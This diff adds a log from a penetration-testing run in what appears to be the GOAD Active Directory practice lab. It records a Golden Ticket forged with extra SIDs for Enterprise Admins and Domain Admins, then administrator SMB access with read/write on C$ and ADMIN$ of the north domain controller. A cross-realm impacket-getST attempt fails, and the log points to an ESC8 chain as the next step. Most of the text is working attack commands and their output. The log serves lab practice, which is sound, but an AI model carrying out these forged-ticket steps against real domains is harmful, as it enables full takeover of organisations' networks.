@@ -1,0 +1,44 @@
+# 2026-06-27T10:35:55-10:00
+# phase: 4.5_domain-dominance
+# tag:   04_golden-sidhistory
+# command: bash /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_helpers/golden_sidhistory.sh
+---
+[*] Forge Golden Ticket in NORTH with ExtraSids = sevenkingdoms EA(519) + DA(512)
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Creating basic skeleton ticket and PAC Infos
+[*] Customizing ticket for north.sevenkingdoms.local/Administrator
+[*] 	PAC_LOGON_INFO
+[*] 	PAC_CLIENT_INFO_TYPE
+[*] 	EncTicketPart
+[*] 	EncAsRepPart
+[*] Signing/Encrypting final ticket
+[*] 	PAC_SERVER_CHECKSUM
+[*] 	PAC_PRIVSVR_CHECKSUM
+[*] 	EncTicketPart
+[*] 	EncASRepPart
+[*] Saving ticket in Administrator.ccache
+
+[*] Ticket saved:
+-rw-rw-r-- 1 kali kali 1458 Jun 27 10:35 /tmp/Administrator.ccache
+
+[*] Validate intra-realm: SMB shares on WINTERFELL (north DC) as forged Administrator
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [+] NORTH.SEVENKINGDOMS.LOCAL\Administrator from ccache (Pwn3d!)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Enumerated shares
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       Share           Permissions     Remark
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       -----           -----------     ------
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       ADMIN$          READ,WRITE      Remote Admin
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       C$              READ,WRITE      Default share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       IPC$            READ            Remote IPC
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       NETLOGON        READ,WRITE      Logon server share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       SYSVOL          READ,WRITE      Logon server share
+
+[*] Cross-realm step (will hit impacket KDC_ERR_WRONG_REALM in v0.14 — known limitation):
+[*]   impacket-getST -k -no-pass -spn cifs/kingslanding.sevenkingdoms.local -dc-ip 192.168.56.11 north.sevenkingdoms.local/Administrator
+
+[*] Getting ST for user
+Kerberos SessionError: KDC_ERR_WRONG_REALM(Reserved for future use)
+
+[*] Note: SIDhistory attack proven viable (ticket forged, intra-realm admin confirmed).
+[*] Forest compromise will instead use the ESC8 chain (next step, 4.5.05).
